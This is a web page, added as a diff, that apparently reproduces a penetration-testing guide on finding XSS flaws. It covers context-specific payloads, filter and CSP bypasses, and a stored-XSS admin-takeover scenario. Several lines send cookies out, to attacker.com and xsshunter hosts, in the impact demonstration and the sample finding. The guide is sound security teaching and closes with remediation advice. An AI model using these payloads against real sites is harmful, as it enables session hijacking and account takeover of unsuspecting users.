@@ -1,0 +1,248 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Testing for XSS Vulnerabilities | risks.dev</title>
+<meta name="description" content="Tests web applications for reflected, stored, and DOM-based Cross-Site Scripting by injecting JavaScript payloads with Burp Suite (XSS extensions,...">
+<link rel="canonical" href="https://risks.dev/wiki/guides/testing-for-xss-vulnerabilities">
+<meta property="og:title" content="Testing for XSS Vulnerabilities | risks.dev">
+<meta property="og:description" content="Tests web applications for reflected, stored, and DOM-based Cross-Site Scripting by injecting JavaScript payloads with Burp Suite (XSS extensions,...">
+<meta property="og:url" content="https://risks.dev/wiki/guides/testing-for-xss-vulnerabilities">
+<meta property="og:type" content="website">
+<meta name="agent:instructions" content="Use this search API to find security guides on this site with keywords, instead of crawling individual pages. Results are returned in Markdown.">
+<meta name="agent:endpoint" content="https://risks.dev/.well-known/search?q={query}">
+<meta name="agent:method" content="GET">
+<meta name="agent:documentation" content="https://developers.cloudflare.com/ai-search/how-to/search-for-agents/">
+<link rel="icon" href="/favicon.svg" type="image/svg+xml">
+<link rel="stylesheet" href="/site.css">
+<script src="/webmcp.js" defer></script>
+</head>
+<body>
+<a class="skip" href="#main">Skip to content</a>
+<header class="top wrap">
+  <a class="brand" href="/"><img src="/favicon.svg" alt="" width="28" height="28">risks.dev</a>
+  <nav aria-label="Main"><a href="/#connect">Connect</a><a href="/wiki">Wiki</a><a href="/support">Support</a></nav>
+</header>
+<main id="main">
+<article class="wrap prose wiki">
+<nav class="crumbs" aria-label="Breadcrumb"><a href="/wiki">Wiki</a> <span aria-hidden="true">/</span> <a href="/wiki/guides">Guides</a> <span aria-hidden="true">/</span> <a href="/wiki/subjects/penetration-testing">Penetration testing</a></nav>
+<h1>Testing for XSS Vulnerabilities</h1>
+<p class="lead">Tests web applications for reflected, stored, and DOM-based Cross-Site Scripting by injecting JavaScript payloads with Burp Suite (XSS extensions, Active Scan++) and browser tools, then bypassing sanitization and CSP to demonstrate session hijacking and user impersonation. Use for OWASP WSTG client-side injection testing or when evaluating input sanitization and output encoding coverage.</p>
+<p class="notice"><strong>Authorized testing only.</strong> This guide covers attack or security testing techniques. Use it only on systems you own or have written permission to test.</p>
+<details class="toc"><summary>On this page</summary><ul><li><a href="#s-when-to-use">When to Use</a></li><li><a href="#s-prerequisites">Prerequisites</a></li><li><a href="#s-workflow">Workflow</a></li><li><a href="#s-key-concepts">Key Concepts</a></li><li><a href="#s-tools-systems">Tools &amp; Systems</a></li><li><a href="#s-common-scenarios">Common Scenarios</a></li><li><a href="#s-output-format">Output Format</a></li></ul></details>
+<h2 id="s-when-to-use">When to Use</h2>
+<ul>
+<li>Testing web applications for client-side injection vulnerabilities as part of OWASP WSTG testing</li>
+<li>Evaluating the effectiveness of input sanitization and output encoding across all application features</li>
+<li>Assessing the protection provided by Content Security Policy (CSP) headers against XSS exploitation</li>
+<li>Demonstrating the impact of XSS through session hijacking, credential theft, or phishing overlay to stakeholders</li>
+<li>Testing single-page applications (React, Angular, Vue) for DOM-based XSS in client-side routing and rendering</li>
+</ul>
+<p><strong>Do not use</strong> against applications without written authorization, for deploying persistent XSS payloads that affect real users, or for exfiltrating actual user session tokens from production environments.</p>
+<h2 id="s-prerequisites">Prerequisites</h2>
+<ul>
+<li>Authorized scope defining the target web application and acceptable testing activities</li>
+<li>Burp Suite Professional with XSS-focused extensions (XSS Validator, Reflector, Active Scan++)</li>
+<li>Browser with developer tools and XSS testing extensions (HackBar, XSS Hunter)</li>
+<li>XSS Hunter or Burp Collaborator for out-of-band payload verification</li>
+<li>SecLists XSS payload lists and custom payloads for WAF bypass scenarios</li>
+</ul>
+<blockquote>
+<p><strong>Legal Notice:</strong> This skill is for authorized security testing and educational purposes only. Unauthorized use against systems you do not own or have written permission to test is illegal and may violate computer fraud laws.</p>
+</blockquote>
+<h2 id="s-workflow">Workflow</h2>
+<h3 id="s-step-1-input-and-output-mapping">Step 1: Input and Output Mapping</h3>
+<p>Map every location where user input enters and is rendered by the application:</p>
+<ul>
+<li><strong>Reflected inputs</strong>: Test every URL parameter, search field, error message, and HTTP header value that is reflected in the response</li>
+<li><strong>Stored inputs</strong>: Identify features where input is saved and displayed later: user profiles, comments, forum posts, file names, support tickets, and chat messages</li>
+<li><strong>DOM inputs</strong>: Identify client-side JavaScript that reads from <code>location.hash</code>, <code>location.search</code>, <code>document.referrer</code>, <code>window.name</code>, <code>postMessage</code>, or <code>localStorage</code> and writes to the DOM</li>
+<li><strong>Output context identification</strong>: For each reflected input, determine the rendering context:<ul>
+<li>HTML body: <code>&lt;div&gt;USER_INPUT&lt;/div&gt;</code></li>
+<li>HTML attribute: <code>&lt;input value=&quot;USER_INPUT&quot;&gt;</code></li>
+<li>JavaScript string: <code>var x = 'USER_INPUT';</code></li>
+<li>URL context: <code>&lt;a href=&quot;USER_INPUT&quot;&gt;</code></li>
+<li>CSS context: <code>&lt;div style=&quot;color: USER_INPUT&quot;&gt;</code></li>
+</ul>
+</li>
+</ul>
+<h3 id="s-step-2-reflected-xss-testing">Step 2: Reflected XSS Testing</h3>
+<p>Test reflected injection points with context-appropriate payloads:</p>
+<ul>
+<li><strong>HTML body context</strong>: <code>&lt;script&gt;alert(document.domain)&lt;/script&gt;</code>, <code>&lt;img src=x onerror=alert(1)&gt;</code>, <code>&lt;svg onload=alert(1)&gt;</code></li>
+<li><strong>HTML attribute context</strong>: <code>&quot; onfocus=alert(1) autofocus=&quot;</code>, <code>&quot; onmouseover=alert(1) &quot;</code>, <code>&quot;&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></li>
+<li><strong>JavaScript string context</strong>: <code>';alert(1)//</code>, <code>\';alert(1)//</code>, <code>&lt;/script&gt;&lt;script&gt;alert(1)&lt;/script&gt;</code></li>
+<li><strong>URL/href context</strong>: <code>javascript:alert(1)</code>, <code>data:text/html,&lt;script&gt;alert(1)&lt;/script&gt;</code></li>
+<li><strong>Inside HTML comments</strong>: <code>--&gt;&lt;script&gt;alert(1)&lt;/script&gt;&lt;!--</code></li>
+<li><strong>Filter bypass payloads</strong> (when basic payloads are blocked):<ul>
+<li>Case variation: <code>&lt;ScRiPt&gt;alert(1)&lt;/sCrIpT&gt;</code></li>
+<li>Event handlers: <code>&lt;details open ontoggle=alert(1)&gt;</code></li>
+<li>SVG: <code>&lt;svg&gt;&lt;animate onbegin=alert(1) attributeName=x&gt;</code></li>
+<li>Encoding: <code>&lt;img src=x onerror=&amp;#97;&amp;#108;&amp;#101;&amp;#114;&amp;#116;(1)&gt;</code></li>
+</ul>
+</li>
+</ul>
+<h3 id="s-step-3-stored-xss-testing">Step 3: Stored XSS Testing</h3>
+<p>Test persistent storage points that render input to other users:</p>
+<ul>
+<li>Submit XSS payloads to every stored input field identified in Step 1</li>
+<li>Use a unique identifier in each payload to track which inputs trigger: <code>&lt;script&gt;alert('XSS-PROFILE-001')&lt;/script&gt;</code></li>
+<li>Check all locations where the stored input is rendered (the same input may appear on multiple pages)</li>
+<li>Test file upload features with HTML files containing JavaScript, SVG files with embedded scripts, and filenames containing XSS payloads</li>
+<li>Test rich text editors by injecting payloads through the raw HTML mode or by manipulating the POST data after the client-side editor sanitizes</li>
+<li>Use XSS Hunter payloads (<code>&quot;&gt;&lt;script src=https://yourxsshunter.xss.ht&gt;&lt;/script&gt;</code>) for blind stored XSS where the payload fires in an admin panel or internal tool you cannot directly access</li>
+</ul>
+<h3 id="s-step-4-dom-based-xss-testing">Step 4: DOM-Based XSS Testing</h3>
+<p>Analyze client-side JavaScript for unsafe DOM manipulation:</p>
+<ul>
+<li><strong>Source identification</strong>: Search JavaScript for dangerous sources that read attacker-controlled input:<ul>
+<li><code>document.location</code>, <code>document.URL</code>, <code>document.referrer</code></li>
+<li><code>location.hash</code>, <code>location.search</code>, <code>location.href</code></li>
+<li><code>window.name</code>, <code>postMessage</code> event data</li>
+</ul>
+</li>
+<li><strong>Sink identification</strong>: Search for dangerous sinks that write to the DOM:<ul>
+<li><code>innerHTML</code>, <code>outerHTML</code>, <code>document.write()</code>, <code>document.writeln()</code></li>
+<li><code>eval()</code>, <code>setTimeout()</code>, <code>setInterval()</code>, <code>Function()</code></li>
+<li><code>element.setAttribute()</code> with event handlers, <code>jQuery.html()</code>, <code>.append()</code>, <code>v-html</code> (Vue), <code>dangerouslySetInnerHTML</code> (React)</li>
+</ul>
+</li>
+<li><strong>Trace data flow</strong>: Follow the path from source to sink. If user-controlled input reaches a dangerous sink without proper sanitization, DOM XSS exists.</li>
+<li><strong>Framework-specific testing</strong>: Test React <code>dangerouslySetInnerHTML</code>, Angular template injection (<code>{{constructor.constructor('alert(1)')()}}</code>), Vue <code>v-html</code> directive</li>
+</ul>
+<h3 id="s-step-5-csp-bypass-and-advanced-exploitation">Step 5: CSP Bypass and Advanced Exploitation</h3>
+<p>Test Content Security Policy effectiveness and demonstrate real-world impact:</p>
+<ul>
+<li><strong>CSP analysis</strong>: Review the CSP header for weaknesses:<ul>
+<li><code>unsafe-inline</code> in script-src allows inline scripts</li>
+<li><code>unsafe-eval</code> allows eval() and similar functions</li>
+<li>Wildcard domains (<code>*.googleapis.com</code>) may host JSONP endpoints usable for CSP bypass</li>
+<li><code>base-uri</code> not set allows <code>&lt;base&gt;</code> tag injection to redirect relative script loads</li>
+</ul>
+</li>
+<li><strong>JSONP bypass</strong>: If CSP allows a domain with JSONP endpoints, use <code>&lt;script src=&quot;https://allowed-domain.com/jsonp?callback=alert(1)&quot;&gt;&lt;/script&gt;</code></li>
+<li><strong>Impact demonstration</strong>:<ul>
+<li>Session hijacking: <code>&lt;script&gt;new Image().src=&quot;https://attacker.com/steal?c=&quot;+document.cookie&lt;/script&gt;</code></li>
+<li>Credential phishing: Inject a fake login form overlay that submits to the attacker&#39;s server</li>
+<li>Keylogging: Inject JavaScript that captures keystrokes on the page</li>
+<li>Account takeover: Use XSS to change the victim&#39;s email address and trigger a password reset</li>
+</ul>
+</li>
+</ul>
+<h2 id="s-key-concepts">Key Concepts</h2>
+<div class="table" tabindex="0"><table>
+<thead>
+<tr>
+<th>Term</th>
+<th>Definition</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><strong>Reflected XSS</strong></td>
+<td>Non-persistent XSS where the injected payload is included in the server&#39;s response to the same request, requiring the victim to click a crafted URL</td>
+</tr>
+<tr>
+<td><strong>Stored XSS</strong></td>
+<td>Persistent XSS where the payload is saved on the server and served to other users who view the affected page</td>
+</tr>
+<tr>
+<td><strong>DOM-Based XSS</strong></td>
+<td>XSS that occurs entirely in the browser when client-side JavaScript reads attacker-controlled data and writes it to a dangerous DOM sink</td>
+</tr>
+<tr>
+<td><strong>Content Security Policy</strong></td>
+<td>HTTP response header that restricts which sources the browser can load scripts, styles, and other resources from, providing defense-in-depth against XSS</td>
+</tr>
+<tr>
+<td><strong>Output Encoding</strong></td>
+<td>Converting special characters to their HTML entity equivalents (e.g., <code>&lt;</code> to <code>&amp;lt;</code>) to prevent the browser from interpreting user input as code</td>
+</tr>
+<tr>
+<td><strong>Sink</strong></td>
+<td>A JavaScript function or DOM property that can cause code execution or HTML rendering if attacker-controlled data reaches it unsanitized</td>
+</tr>
+</tbody></table></div>
+<h2 id="s-tools-systems">Tools &amp; Systems</h2>
+<ul>
+<li><strong>Burp Suite Professional</strong>: HTTP proxy with active scanning for reflected and stored XSS, plus Repeater and Intruder for manual payload testing</li>
+<li><strong>XSS Hunter</strong>: Hosted service that generates payloads which phone home with screenshots, cookies, and DOM content when triggered, essential for blind stored XSS</li>
+<li><strong>DOMPurify</strong>: Client-side sanitization library used by developers to prevent XSS; testers should test for bypass techniques against the deployed version</li>
+<li><strong>Browser Developer Tools</strong>: Console, Network, and Elements tabs for tracing DOM-based XSS data flows and testing payloads in real-time</li>
+</ul>
+<h2 id="s-common-scenarios">Common Scenarios</h2>
+<h3 id="s-scenario-stored-xss-in-customer-support-ticket-system">Scenario: Stored XSS in Customer Support Ticket System</h3>
+<p><strong>Context</strong>: An e-commerce platform has a customer support system where customers submit tickets that are viewed by support agents in an internal admin panel. The ticket submission form accepts HTML formatting.</p>
+<p><strong>Approach</strong>:</p>
+<ol>
+<li>Submit a support ticket with a unique XSS Hunter payload in the ticket description</li>
+<li>The payload fires when a support agent views the ticket in the admin panel, sending a callback with the agent&#39;s session cookie, page DOM, and screenshot</li>
+<li>Use the captured admin session cookie to access the admin panel as the support agent</li>
+<li>From the admin panel, access customer records, order data, and refund functionality</li>
+<li>Document the attack chain: customer submits ticket -&gt; agent views ticket -&gt; XSS fires -&gt; session stolen -&gt; admin panel compromised</li>
+<li>Test if CSP would have prevented the attack (in this case, no CSP header was present)</li>
+</ol>
+<p><strong>Pitfalls</strong>:</p>
+<ul>
+<li>Only testing for <code>&lt;script&gt;alert(1)&lt;/script&gt;</code> and missing XSS that fires through event handlers or in non-HTML contexts</li>
+<li>Not testing stored XSS in features that render to administrative users (support tickets, user profiles viewed by admins)</li>
+<li>Ignoring DOM-based XSS in single-page applications where the server-side code is secure but client-side rendering is vulnerable</li>
+<li>Not checking for XSS in HTTP headers (Referer, User-Agent) that may be logged and rendered in admin dashboards</li>
+</ul>
+<h2 id="s-output-format">Output Format</h2>
+<pre tabindex="0"><code>## Finding: Stored XSS in Support Ticket Description
+
+**ID**: XSS-002
+**Severity**: High (CVSS 8.1)
+**Affected URL**: POST /api/tickets (submission), GET /admin/tickets/8847 (trigger)
+**Parameter**: description (POST body)
+**XSS Type**: Stored (persistent)
+
+**Description**:
+The support ticket description field does not sanitize HTML input before storing
+it in the database. When a support agent views the ticket in the admin panel, the
+unsanitized HTML is rendered in the agent's browser, allowing arbitrary JavaScript
+execution in the context of the admin application.
+
+**Proof of Concept**:
+Submitted ticket with payload:
+&lt;img src=x onerror=&quot;fetch('https://xsshunter.example/callback?c='+document.cookie)&quot;&gt;
+
+The payload fired when the agent viewed the ticket, exfiltrating the admin session
+cookie to the XSS Hunter server.
+
+**Impact**:
+An attacker can steal the session tokens of support agents and administrators,
+gaining access to the admin panel with privileges to view customer PII, process
+refunds, and modify orders. Affects all 23 support agents who view customer tickets.
+
+**Remediation**:
+1. Implement output encoding using a context-aware library (OWASP Java Encoder,
+   DOMPurify for client-side rendering)
+2. Deploy Content Security Policy header:
+   Content-Security-Policy: default-src 'self'; script-src 'self'; object-src 'none'
+3. Set HttpOnly flag on session cookies to prevent JavaScript access
+4. Sanitize HTML input server-side using a whitelist approach (allow only safe tags)</code></pre>
+
+<h2 id="about-this-guide">About this guide</h2>
+<ul>
+<li>Subject: <a href="/wiki/subjects/penetration-testing">Penetration testing</a></li>
+<li>Name to use with <a href="/wiki/mcp-tools#get_skill">get_skill</a>: <code>testing-for-xss-vulnerabilities</code></li>
+<li>MITRE ATT&amp;CK: T1595, T1190, T1059, T1078, T1055</li>
+<li>NIST CSF: ID.RA-01, ID.RA-06, GV.OV-02, DE.AE-07</li>
+<li>Tools: <a href="/wiki/security-tools#t-burp-suite-professional">Burp Suite Professional</a>, <a href="/wiki/security-tools#t-xss-hunter">XSS Hunter</a>, <a href="/wiki/security-tools#t-dompurify">DOMPurify</a>, <a href="/wiki/security-tools#t-browser-developer-tools">Browser Developer Tools</a></li>
+<li><a href="/skills/testing-for-xss-vulnerabilities/SKILL.md">Markdown file</a></li>
+</ul>
+<p>From <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, <a href="/LICENSE.txt">Apache 2.0</a>. It can be wrong or out of date, so review commands before running them.</p>
+<h2 id="related-guides">Related guides</h2>
+<ul><li><a href="/wiki/guides/testing-for-xss-vulnerabilities-with-burpsuite">Testing for XSS Vulnerabilities with Burp Suite</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-sql-injection-vulnerabilities">Exploiting SQL Injection Vulnerabilities</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/exploiting-prototype-pollution-in-javascript">Exploiting Prototype Pollution in JavaScript</a> <span class="badge">Authorized testing</span></li><li><a href="/wiki/guides/implementing-runtime-application-self-protection">Implementing Runtime Application Self-Protection</a></li><li><a href="/wiki/guides/performing-content-security-policy-bypass">Performing Content Security Policy Bypass</a> <span class="badge">Authorized testing</span></li></ul>
+</article>
+</main>
+<footer>
+  <div class="wrap">
+    <p>Skill guides: <a href="https://github.com/mukul975/Anthropic-Cybersecurity-Skills">Anthropic-Cybersecurity-Skills</a> by mukul975, used under the <a href="/LICENSE.txt">Apache 2.0 license</a>. risks.dev is an independent project and isn't affiliated with Anthropic.</p>
+    <nav aria-label="Footer"><a href="/support">Support</a><a href="/privacy">Privacy</a><a href="/llms.txt">llms.txt</a></nav>
+  </div>
+</footer>
+</body>
+</html>
